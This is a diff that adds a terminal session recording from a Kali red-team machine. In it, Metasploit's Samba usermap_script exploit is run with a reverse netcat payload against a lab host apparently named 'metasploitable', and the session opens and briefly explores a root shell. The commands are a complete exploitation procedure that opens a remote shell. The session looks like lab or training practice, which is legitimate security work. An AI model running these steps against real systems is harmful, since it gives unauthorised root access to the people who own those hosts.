@@ -1,0 +1,72 @@
+Script started on 2026-12-07 22:35:00+00:00 [TERM="xterm" TTY="/dev/pts/1" COLUMNS="205" LINES="48"]
+[?2004h]0;root@kali-redteam: /workspace[;94m┌──([1;31mroot㉿kali-redteam[;94m)-[[0;1m/workspace[;94m]
+[;94m└─[1;31m#[0m [;94m└─[1;31m#[0m [7mmsfconsole[27m
+[A[C[C[C[Cmsfconsole
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C
+[?2004lMetasploit tip: Use the capture plugin to start multiple 
+authentication-capturing and poisoning services
+[*] Starting the Metasploit Framework console.../[*] Starting the Metasploit Framework console...-[*] Starting the Metasploit Framework console...\[*] starting the Metasploit Framework console...|[*] STarting the Metasploit Framework console.../                                                  
+[0m[36m[0m[1m[31m
+                                   .,,.                  .
+                                .\$$$$$L..,,==aaccaacc%#s$b.       [37md[32m8,    [37md8[32mP
+                     [37md8[36mP        [31m#$$$$$$$$$$$$$$$$$$$$$$$$$$$b.    [37m`BP  d88[32m8888p
+                  [37md[36m888888P      [31m'7$$$$\""""''^^`` .7$$$|D*"'```         [37m?[32m88'
+  [37md8[36mbd8b.d8p [37md8[36m888b [37m?[36m88' [37md88[36m8b8b[31m            _.os#$|8*"`   [37md8[32mP       [37m?8[32mb  88P
+  [37m8[36m8P`?P'?P [37md8[36mb_,dP 88P [37md8[36mP' ?88[31m       .oaS###S*"`       [37md8[32mP [37md88[32m88b $whi?[32m88b 88b
+ [36md88  d8 ?8 88b     [37m8[36m8b 88b  ,88b [31m.osS$$$$*" [32m?88,.d88b, [37md[32m88 [37md[32m8P' ?88 88P `?8b
+[36md88' d88b 8b`?8888P'`?8b`?88P'[31m.aS$$$$Q*"`    [32m`?88'  ?88 ?88 88b  d88 d88[31m
+                          .a#$$$$$$"`          [32m88b  d8P  88b`?8888P'[31m
+                       ,s$$$$$$$"`             [32m888888P'   88n[31m      _.,,,ass;:
+                    .a$$$$$$$P`               [32md88P'[31m    .,.ass%#S$$$$$$$$$$$$$$'
+                 .a$###$$$P`           _.,,-aqsc#SS$$$$$$$$$$$$$$$$$$$$$$$$$$'
+              ,a$$###$$P`  _.,-ass#S$$$$$$$$$$$$$$$$$$$$$$$$$$$$$$$$####SSSS'
+           .a$$$$$$$$$$SSS$$$$$$$$$$$$$$$$$$$$$$$$$$$$SS##==--""''^^/$$$$$$'
+[37m___________[0m_____________________________[1m[30m_______________________[31m   ,&$$$$$$'[30m_____[31m
+                                                                 ll&&$$$$'
+                                                              .;;lll&&&&'
+                                                            ...;;lllll&'
+                                                          ......;;;llll;;;....
+                                                           ` ......;;;;... .  .
+[0m
+
+       =[ [33mmetasploit v6.5.9-dev[0m                                 ]
++ -- --=[ 2,720 exploits - 1,371 auxiliary - 2,651 payloads     ]
++ -- --=[ 436 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+[?1034h[4mmsf[0m [0m> use exploit/multi/samba/usermap_script
+[0m[1m[34m[*][0m No payload configured, defaulting to cmd/unix/reverse_netcat
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set RHOSTS 172.28.0.10
+[0mRHOSTS => 172.28.0.10
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set RPORT 445
+[0mRPORT => 445
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set LHOST 172.28.0.20
+[0mLHOST => 172.28.0.20
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set LPORT 4444
+[0mLPORT => 4444
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> exploit
+[0m[1m[34m[*][0m Started reverse TCP handler on 172.28.0.20:4444 
+[1m[34m[*][0m Command shell session 1 opened (172.28.0.20:4444 -> 172.28.0.10:56720) at 2026-12-07 22:36:11 +0000
+
+[0mid
+uid=0(root) gid=0(root)
+whoami
+root
+hostname
+metasploitable
+uname -a
+Linux metasploitable 7.3.6-arch1-2 #1 SMP PREEMPT_DYNAMIC Sat, 28 Nov 2026 21:15:57 +0000 x86_64 GNU/Linux
+cat /etc/os-release
+cat: /etc/os-release: No such file or directory
+exit
+exit
+[1m[34m[*][0m 172.28.0.10 - Command shell session 1 closed.
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> exit
+[0m
+[?2004h]0;root@kali-redteam: /workspace[;94m┌──([1;31mroot㉿kali-redteam[;94m)-[[0;1m/workspace[;94m]
+[;94m└─[1;31m#[0m [;94m└─[1;31m#[0m e[;94m└─[1;31m#[0m [Cx[;94m└─[1;31m#[0m [C[Cit
+[?2004lexit
+
+Script done on 2026-12-07 22:38:42+00:00 [COMMAND_EXIT_CODE="0"]
